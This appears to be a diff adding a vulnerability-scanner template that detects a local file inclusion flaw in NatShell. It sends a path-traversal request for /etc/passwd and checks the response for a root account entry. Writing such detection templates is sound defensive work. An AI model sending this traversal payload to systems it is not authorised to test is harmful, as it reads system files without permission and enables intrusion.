@@ -1,0 +1,22 @@
+id: natshell-path-traversal
+info:
+  name: NatShell - Local File Inclusion
+  severity: high
+  tags:
+  - natshell
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/download.php?file=../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - toor:[x*]:0:0
+  - type: status
+    status:
+    - 200
